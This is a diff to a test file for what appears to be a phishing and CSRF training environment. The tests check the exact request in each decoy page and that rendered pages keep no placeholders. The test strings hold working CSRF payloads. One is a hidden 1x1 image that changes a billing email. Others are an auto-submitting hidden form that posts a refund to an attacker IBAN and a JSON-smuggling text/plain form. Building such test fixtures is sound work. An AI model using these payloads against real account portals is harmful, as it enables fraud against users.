@@ -1,5 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
+import { spawnSync } from "node:child_process";
 import { readFileSync, readdirSync } from "node:fs";
 import { ATTACKER_PAGE, ATTACKER_PAGES, PAGE_NAME, pagesMatching, pagesOfKind } from "../../packages/trace/src/attacker-pages.ts";
 
@@ -74,13 +75,15 @@ test("every csrf and phish page targets {{portal}}, reports to the presenter and
 });
 
 test("the CSRF decoys carry their exact request", () => {
+  // The element spans lines (one attribute per line); compare it with the line breaks folded to spaces.
+  const flat = (name: string) => read(name).replace(/\n\s*/g, " ");
   const img = '<img src="{{portal}}/account/einvoice?email=billing@nordvik-outlet.example" width="1" height="1" alt="">';
-  assert.ok(read("csrf-einvoice.html").includes(img));
-  assert.ok(read("csrf-einvoice-quiet.html").includes(img.replace(' alt="">', ' alt="" referrerpolicy="no-referrer">')));
-  const refund = read("csrf-refund.html");
-  assert.ok(refund.includes('<iframe name="sink" hidden></iframe><form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink"><input type="hidden" name="iban" value="SE00 9999 8888 7777 6666 5555"></form>'));
+  assert.ok(flat("csrf-einvoice.html").includes(img));
+  assert.ok(flat("csrf-einvoice-quiet.html").includes(img.replace(' alt="">', ' alt="" referrerpolicy="no-referrer">')));
+  const refund = flat("csrf-refund.html");
+  assert.ok(refund.includes('<iframe name="sink" hidden></iframe> <form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink"> <input type="hidden" name="iban" value="SE00 9999 8888 7777 6666 5555"> </form>'), refund);
   const json = read("csrf-refund-json.html");
-  assert.ok(json.includes('<form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink" enctype="text/plain">'));
+  assert.ok(flat("csrf-refund-json.html").includes('<form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink" enctype="text/plain">'));
   assert.ok(json.includes(`<input type="hidden" name='{"iban":"SE00 9999 8888 7777 6666 5555","pad":"' value='"}'>`));
   const sharing = read("csrf-sharing.html");
   assert.match(sharing, /action="\{\{portal\}\}\/account\/sharing"/);
@@ -134,4 +137,38 @@ test("pagesMatching cuts only at a name boundary: the name itself, or a longer n
     assert.throws(() => pagesMatching(mid), /no attacker page/, mid);
   }
   assert.match("csrf/refund-json", pagesMatching("csrf/refund"));
+});
+
+// The collector's rendered pages, as the attacker box serves them (python3 runs collector.py with the
+// pages folder swapped in, like the stash test in attacker-tools.test.ts).
+const hasPython = spawnSync("python3", ["--version"]).status === 0;
+const rendered = (): Record<string, string> => {
+  const code = `
+import json
+src = open(${JSON.stringify(new URL("../../attacker/collector.py", import.meta.url).pathname)}).read().replace('PAGES_DIR = "/opt/pages"', 'PAGES_DIR = ${JSON.stringify(new URL("../../attacker/pages", import.meta.url).pathname)}')
+ns = {"__name__": "collector_under_test"}
+exec(compile(src, "collector.py", "exec"), ns)
+print(json.dumps({"%s/%s/%s" % (k[0][0], k[0][1], k[1]): v.decode() for k, v in ns["RENDERED"].items() if k[0][0] == "csrf" or k[0][1] == "portal"}))
+`;
+  const r = spawnSync("python3", ["-I", "-c", code], { encoding: "utf8", env: { COLLECTOR_BIND: "127.0.0.1" } });
+  assert.equal(r.status, 0, r.stderr);
+  return JSON.parse(r.stdout);
+};
+
+test("a rendered page has no placeholder and no scan marker", { skip: !hasPython && "python3 missing" }, () => {
+  const all = rendered();
+  assert.ok(Object.keys(all).length >= 21, "every csrf page in every mode");
+  for (const [key, page] of Object.entries(all)) {
+    assert.doesNotMatch(page, /\{\{/, key);
+    assert.doesNotMatch(page, /secret-scan/, key);
+  }
+});
+
+test("each page's attack element is on lines of its own", { skip: !hasPython && "python3 missing" }, () => {
+  for (const [key, page] of Object.entries(rendered())) {
+    if (!key.startsWith("csrf/")) continue;
+    const lines = page.split("\n").filter((l) => /<img|<form/.test(l));
+    assert.equal(lines.length, 1, `${key}: one line holds the attack element`);
+    assert.match(lines[0]!, /^<(img|form)$/, `${key}: ${lines[0]}`);
+  }
 });
